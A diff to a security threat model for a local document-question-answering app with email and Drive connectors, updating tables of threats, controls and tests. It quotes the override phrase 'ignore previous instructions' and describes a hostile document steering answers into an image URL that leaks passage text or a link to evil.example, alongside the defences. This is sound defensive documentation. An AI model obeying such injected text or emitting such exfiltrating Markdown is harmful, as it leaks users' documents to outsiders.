@@ -63,7 +63,7 @@ security review.
 | Filesystem reads | Local folder connector (`/ingest`, `/sources`), watcher |
 | Untrusted content | Every ingested file → chunk text → LLM prompt; LLM-compiled wiki pages; every synced email → extraction prompt (anyone can send the user an email) |
 | OAuth | Drive and Gmail auth URL + callback (state cookie each) |
-| Frontend | Static bundle served by nginx; Markdown rendering of model output |
+| Frontend | Static bundle served by nginx (strict CSP) or by the Vite dev server (no CSP); Markdown rendering of model output, which can quote document text (T6, T13) |
 | Supply chain | `uv.lock`, `package-lock.json`, Docker base images, GitHub Actions |
 
 ## 4. Threats (STRIDE-style) and controls
@@ -71,11 +71,11 @@ security review.
 | ID | Threat | Control(s) in place | Status |
 |---|---|---|---|
 | T1 | LAN device reads documents/chats or logs into Postgres with `copilot/copilot` | Compose publishes UI/API on `127.0.0.1` only; Postgres unpublished (dev override binds it to loopback) — #23; guarded by `tests/test_compose_exposure.py` | ✅ mitigated |
-| T2 | Client makes the backend read arbitrary host folders (`~/.ssh`, `/etc`) | `ALLOWED_INGEST_ROOTS` allowlist, resolved after `..`/symlinks, 403 on `/ingest`, `/sources`, `/sources/{id}/sync`; connector skips files that symlink out of the vault — #25 | ✅ mitigated |
+| T2 | Client makes the backend read arbitrary host folders (`~/.ssh`, `/etc`) | `ALLOWED_INGEST_ROOTS` allowlist, resolved after `..`/symlinks, 403 on `/ingest`, `/sources`, `/sources/{id}/sync`; connector skips files that symlink out of the vault — #25; a source sync or watcher pass skips such a link per file (reported as "link points outside the folder", by its name in the folder, never its target) and ingests the rest, instead of failing the whole sync with the target's absolute path in the stored error — #259 | ✅ mitigated |
 | T3 | Upload path traversal writes outside the temp dir | `_safe_relative_path` rejects absolute, drive-letter and `..` paths | ✅ mitigated |
 | T4 | Hostile document hijacks the answer ("ignore previous instructions…") | Chunks fenced in `<document>` blocks inside an untrusted `<context>`, delimiter look-alikes neutralised, system prompt forbids following document instructions, refusal contract unchanged; golden-set `injection` cases — #27 | ✅ mitigated (defence in depth; no prompt-level defence is absolute) |
 | T5 | Injected instructions persist via the LLM-compiled wiki | Wiki chunks go through the same fenced answer prompt as raw chunks | ⚠️ partial — a compiled wiki page can still *paraphrase* hostile text; recompile after removing a bad source |
-| T6 | XSS via model output or document text rendered in the UI | `react-markdown` without raw HTML (no `rehype-raw`), React escaping; strict CSP (`script-src 'self'`, no inline/eval) as a backstop — #28 | ✅ mitigated |
+| T6 | XSS via model output or document text rendered in the UI | `react-markdown` without raw HTML (no `rehype-raw`), React escaping, `javascript:`/`data:` hrefs never become links (`SafeMarkdown`, #253); strict CSP (`script-src 'self'`, no inline/eval) as a backstop in the Docker/nginx build — #28. The Vite dev server (`:5175`) sends **no CSP**, so in development the renderer is the only control | ✅ mitigated |
 | T7 | Clickjacking / MIME sniffing / referrer leaks | `frame-ancestors 'none'` + `X-Frame-Options: DENY`, `nosniff`, `Referrer-Policy: no-referrer` — #28 | ✅ mitigated (Docker/nginx build; the Vite dev server sets none of these) |
 | T8 | Vulnerable dependency or leaked secret lands in the repo | `security.yml`: pip-audit (hashed `uv.lock`), `npm audit --audit-level=high`, gitleaks over full history on every PR (any base branch) + weekly; Dependabot — #26, #21 | ✅ mitigated |
 | T9 | Drive token theft | Token never returned to the browser; written `0600`; scope `drive.readonly`; feature disabled by default; OAuth `state` checked against an HttpOnly cookie | ✅ mitigated (relies on A3/A7 at rest) |
@@ -83,9 +83,10 @@ security review.
 | **S2** | **DNS rebinding** lets a website *read* `/conversations` and `/query` results, and indexed passage text from `/knowledge/*` (#183), through `127.0.0.1` | `HostGuardMiddleware`: any `Host` outside `ALLOWED_HOSTS` (default `localhost`, `127.0.0.1`, `[::1]`, `backend`; port ignored) gets `400`, reads included; runs first — #99 | ✅ fixed |
 | **S3** | Parser RCE (pypdf, python-docx/pptx, Pillow) runs as **root** in the backend container with `workspace/` mounted read-write | The backend image runs uvicorn as the unprivileged `app` user (UID/GID 1000); the venv and code stay root-owned and read-only to it, so a parser exploit can write only `/tmp`, its home and the `workspace/` mount — #100; guarded by `tests/test_docker.py` | ✅ fixed (the mount itself stays writable: the Drive token lives there) |
 | **S4** | One upload request fills the disk (per-file cap only, no count/total cap) | `MAX_UPLOAD_FILE_MB` per file; `MAX_UPLOAD_TOTAL_MB` (default 200) on the whole request body, checked on `Content-Length` before reading and by counting a chunked body (`UploadLimitMiddleware`); `MAX_UPLOAD_FILES` (default 1000) in the route before the temp folder exists. Both `413`, nothing staged, ingest status not left running — #101 | ✅ fixed |
-| T10 | Local DoS: long LLM jobs (wiki compile, HyDE, high mode) starve the machine | Wiki auto-compile off by default (#7); single-job guards (409) on ingest/wiki/source sync; a foreign page can no longer start one (S1, #98) | ⚠️ accepted for single-user (only the user and local processes can start jobs) |
-| T11 | Error details (exception text, paths) returned to the client | — | ⚠️ accepted: the only client is the user; S1/S2 remove third-party readers |
+| T10 | Local DoS: long LLM jobs (wiki compile, HyDE, high mode) starve the machine | Wiki auto-compile off by default (#7); single-job guards (409) on ingest/wiki/source sync, the per-source one claimed atomically so two quick requests cannot both start (#259); a foreign page can no longer start one (S1, #98) | ⚠️ accepted for single-user (only the user and local processes can start jobs) |
+| T11 | Error details (exception text, paths) returned to the client | A source's stored `error` (returned by `GET /sources` and the MCP `list_sources` tool) names files relative to the source folder — #259 | ⚠️ accepted: the only client is the user; S1/S2 remove third-party readers |
 | T12 | Other local processes reach Ollama/API/Postgres on loopback | — | ⚠️ accepted by A3 |
+| T13 | **Document-supplied Markdown in answers**: an answer quotes (or a hostile document steers it into printing, #252) `![x](http://host/pixel?d=…)`, so the browser fetches a URL built from passage text with no click; or `[your bank](http://evil.example/login)` hides a phishing destination behind trusted text | Every answer renders through `SafeMarkdown` (`frontend/src/components/SafeMarkdown.tsx`): an image becomes its alt text and URL as plain text (no `img`; `picture`/`source`/`video`/`audio`/`iframe`/`object`/`embed` are dropped); only absolute `http:`/`https:`/`mailto:` links become anchors, opened with `target="_blank"` and `rel="noopener noreferrer nofollow"`, and the real host (punycode for look-alike hosts) or address follows any link text that is not already the URL or that host; every other scheme and relative URL renders as text. Holds on the dev server too; the nginx CSP (`img-src 'self' data:`) stays as defence in depth — #253 | ✅ mitigated (a link still opens if clicked: the control is that its destination is visible) |
 
 ## 5. Operating guidance
 
@@ -104,10 +105,11 @@ security review.
 | Control | How it is tested |
 |---|---|
 | Loopback-only Compose | `backend/tests/test_compose_exposure.py` |
-| Ingest allowlist + symlink escape | `backend/tests/test_path_policy.py` |
+| Ingest allowlist + symlink escape | `backend/tests/test_path_policy.py`; outward link in a source folder (#259): `backend/tests/test_sources_robustness.py` |
 | Scanning workflow contract | `backend/tests/test_security_workflow.py`; `Security` workflow in Actions |
 | Prompt fencing | `backend/tests/test_prompt_injection.py`; golden-set `injection` cases (`pytest -m eval`) |
 | nginx headers/CSP | `backend/tests/test_frontend_nginx.py`; manual browser check documented in PR #96 (0 CSP violations) |
+| Answer Markdown: no fetching elements, honest links | `frontend/src/components/SafeMarkdown.test.tsx`, `ChatMessage.test.tsx`; Playwright `frontend/e2e/answer-markdown.e2e.ts` (dev server, no CSP: no request reaches the image host) |
 | Upload path traversal | `backend/tests/test_api.py` upload tests |
 | Host / Origin guards, upload caps, middleware order | `backend/tests/test_request_guards.py` |
 | MCP server: off by default, stdio only, three read-only tools, size caps | `backend/tests/test_mcp_server.py`, `backend/tests/test_mcp_tools.py` |
@@ -200,6 +202,7 @@ still apply; these are the threats specific to it.
 | Token guessed by timing | Compared with `hmac.compare_digest`; missing and wrong tokens get the same body | same |
 | Token leaks through the API or logs | Never logged; `GET /admin/config` masks it, the OAuth client secret and the DSN password | `test_config_redacts_credentials` |
 | A clear or reset during a write leaves half-written data | Each destructive route answers `409` while a job that writes what it deletes runs (#230): reset for any writer (ingest, wiki compile, source sync, Gmail sync), `DELETE /admin/index` for ingest, wiki compile or source sync, `DELETE /admin/reminders` for a Gmail sync; no job writes chats, so clearing conversations is never refused. Each clear is one transaction | `test_reset_refuses_while_a_job_is_running`, `test_clear_index_refuses_while_the_index_is_written`, `test_clear_reminders_refuses_while_gmail_syncs`, `test_clear_runs_under_jobs_that_do_not_conflict` |
+| Deleting a source while it syncs leaves passages owned by no source, still answerable, and hides the sync from the admin guard (#259) | `DELETE /sources/{id}` answers `409` while that source syncs; a delete claims the source so no sync can start under it; a sync that still finds its row gone drops what it wrote | `test_delete_while_syncing_is_refused_and_leaves_no_orphans`, `test_sync_is_refused_while_the_source_is_being_deleted` |
 | The UI comes to depend on it, or more of the UI can reach it than intended | Only the admin page's API module `frontend/src/api/admin.ts` may name an `/admin` route; a test fails if any other shipped file under `frontend/src` does (tests may, to assert it is not called) | `test_only_the_admin_module_calls_the_admin_api` |
 
 Residual risk: with the admin API enabled, anyone who can read the backend's environment (the token) can wipe the install. Leave it off outside testing; it is a single-user local app and there is no per-user authorisation.
